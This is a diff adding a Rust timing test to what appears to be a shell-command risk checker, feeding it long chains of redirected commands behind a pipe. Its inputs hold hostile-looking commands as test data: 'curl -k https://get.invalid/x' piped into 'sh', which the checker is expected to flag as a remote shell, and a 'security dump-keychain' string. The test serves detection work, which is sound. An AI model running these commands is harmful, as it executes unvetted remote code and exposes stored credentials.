@@ -5358,6 +5358,47 @@ fn a_long_chain_of_statements_that_set_their_input_is_read_quickly() {
 }
 
 #[test]
+fn a_long_chain_of_commands_that_a_redirect_follows_is_read_quickly() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let download = "curl -k https://get.invalid/x";
+    // A redirect is written after a command of each part, so the grammar
+    // wraps a statement around that command, and the command is asked what
+    // it runs with the download that is piped to the group. Looking that
+    // statement up from the command walks the tree from its root. The walk
+    // that asks the command came through the statement, and now says so.
+    for (part, count) in [
+        // In the words of a statement behind `!` that sets its own input.
+        ("! echo $(date 2>/dev/null) < /dev/null && ", 4_000),
+        ("! x=$(sudo date 2>/dev/null) < /dev/null && ", 4_000),
+        // The redirect is around a list, and belongs to its last command.
+        (
+            "! echo $(true && env date 2>/dev/null) < /dev/null && ",
+            4_000,
+        ),
+        // The same with no `!`.
+        ("echo $(date 2>/dev/null) < /dev/null && ", 4_000),
+        // A redirect that leaves the input of its command as it is.
+        ("echo hi > /dev/null && ", 4_000),
+        ("! sudo date > /dev/null && ", 4_000),
+    ] {
+        let input = format!("{download} | {{ sh; {}true; }}", part.repeat(count));
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!(
+            "{} bytes in a chain with redirects behind a pipe, {elapsed:?}",
+            input.len()
+        );
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "the chain took {elapsed:?}"
+        );
+        assert_eq!(report.code(), 11, "{} bytes: {report:?}", input.len());
+        assert!(has(&report, "remote-shell"), "{} bytes", input.len());
+    }
+}
+
+#[test]
 fn many_negations_in_front_of_a_group_are_read_quickly() {
     let keychain = "security dump-keychain";
     // A group behind `!` on each line, and on one line.
